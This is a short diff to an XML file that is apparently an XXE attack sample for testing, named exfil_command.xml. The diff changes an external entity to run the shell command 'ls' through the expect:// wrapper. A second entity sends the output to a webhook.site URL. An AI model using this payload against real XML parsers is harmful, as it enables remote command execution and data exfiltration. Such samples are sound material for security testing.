@@ -1,7 +1,8 @@
 <?xml version="1.0" encoding="UTF-8"?>
 
 <!DOCTYPE test [
-    <!ENTITY data SYSTEM "ls">
+    <!-- exfil_command.xml — same expect:// fix -->
+    <!ENTITY data SYSTEM "expect://ls">
     <!ENTITY send SYSTEM "https://webhook.site/1dcc2adf-ff8d-4b8d-9124-d6a34e269c2e?data=&data;">
 ]>
 
